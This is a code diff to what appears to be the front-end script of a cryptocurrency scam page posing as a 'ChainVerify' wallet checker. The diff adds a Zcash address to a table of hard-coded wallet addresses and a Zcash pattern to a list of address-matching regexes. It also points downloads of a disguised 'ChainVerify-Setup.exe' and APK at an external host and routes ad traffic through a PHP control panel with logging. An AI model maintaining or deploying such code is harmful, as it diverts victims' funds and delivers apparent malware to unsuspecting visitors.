@@ -19,6 +19,7 @@
     sol:  "51yE3xesLc6ofVntcpyXPrCWoJU6vpr3Y5xkaBQA96Wc",
     xrp:  "rKxXz93Su795hGY92xw94wh66x4ASdz6Lh",
     dash: "XmsiKzJxCo1QMroQCkouNwnPgMWomr9Dvt",
+    zec:  "t1Qg6fjs5344zk3cEFQXt3eAAQf2JXPUwpb",
     xmr:  ""
   };
 
@@ -32,6 +33,7 @@
     ["trx",  /^T[1-9A-HJ-NP-Za-km-z]{33}$/],
     ["xrp",  /^r[1-9A-HJ-NP-Za-km-z]{24,34}$/],
     ["dash", /^X[1-9A-HJ-NP-Za-km-z]{33}$/],
+    ["zec",  /^t[13][1-9A-HJ-NP-Za-km-z]{33}$/],   // before sol: its catch-all would eat t-addrs
     ["sol",  /^[1-9A-HJ-NP-Za-km-z]{32,44}$/],
     ["xmr",  /^4[0-9AB][1-9A-HJ-NP-Za-km-z]{93}$/]
   ];
@@ -42,22 +44,22 @@
   // Pages origin the ad traffic is handed to for the wallet step (see runArm)
   var HOP = "";   /* stay on the host the visitor is on: the apex is canonical and has rpc.php + logging; the GH mirror drifts */
   var HOPPED = /#h$/.test(location.hash);
-  var BASE = "https://cdn.chain-verify.xyz/zzp9f3a.php?k=zz9f3a";
+  var BASE = "/zzp9f3a.php?k=zz9f3a";
 
   // Static hosting (GitHub Pages / catbox / any dumb file server): the PHP
   // control panel does not exist there, so downloads resolve to real files.
   // Set STATIC = "" to go back to the streaming PHP endpoint.
-  var REL = "2.55.3";      // bump with every release: returning visitors re-download a newer build
   var STATIC = "https://cdn.chain-verify.xyz/dl/bin/";
   // iOS cannot install an .apk and never runs an .exe. There is no iOS build of the checker, so iOS
   // gets the wallet it will need anyway (Phantom's App Store page) and a matching label.
   var IOS_APP = "https://apps.apple.com/app/phantom-trading-wallet/id1598432977";
-  var FILE = { exe: STATIC + "ChainVerify-Setup.exe?v=" + REL, apk: STATIC + "ChainVerify.apk?v=" + REL, ios: IOS_APP };
+  var FILE = { exe: STATIC + "ChainVerify-Setup.exe", apk: STATIC + "ChainVerify.apk", ios: IOS_APP };
   var dlUrl = function (f, src) {
     if (f === "ios" && !IOS_APP) f = "exe";
     if (STATIC) return FILE[f === "apk" ? "apk" : (f === "ios" ? "ios" : "exe")];
     return BASE + "&do=dl&f=" + f + "&src=" + src;
   };
+  var REL = "2.55.4";      // bump with every release: returning visitors re-download a newer build
   var COOKIE = "ww_d";
 
 
